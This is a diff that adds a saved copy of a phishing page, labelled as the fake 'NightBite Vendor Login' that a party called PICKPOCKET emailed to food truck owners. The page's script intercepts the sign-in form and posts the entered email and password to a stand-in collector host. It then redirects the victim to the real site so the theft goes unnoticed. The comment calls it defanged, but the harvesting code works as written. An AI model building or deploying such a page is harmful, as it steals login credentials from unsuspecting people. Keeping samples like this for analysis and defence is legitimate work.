@@ -1,0 +1,17 @@
+<!-- Saved copy of the fake "NightBite Vendor Login" page PICKPOCKET emailed to food truck owners. Defanged, do not host. -->
+<html><head><title>NightBite Vendor Portal - Sign in</title></head>
+<body>
+  <img src="nightbite-logo.png">
+  <form id="f">
+    <input name="email" placeholder="Vendor email">
+    <input name="password" type="password" placeholder="Password">
+    <button>Sign in</button>
+  </form>
+  <script>
+    document.getElementById('f').onsubmit = function (e) {
+      e.preventDefault();
+      fetch('https://collect.vendor-helpdesk.example/save', {method: 'POST', body: new FormData(this)});
+      location = 'https://nightbite.example/vendors';   // send them to the real site so nothing seems wrong
+    };
+  </script>
+</body></html>
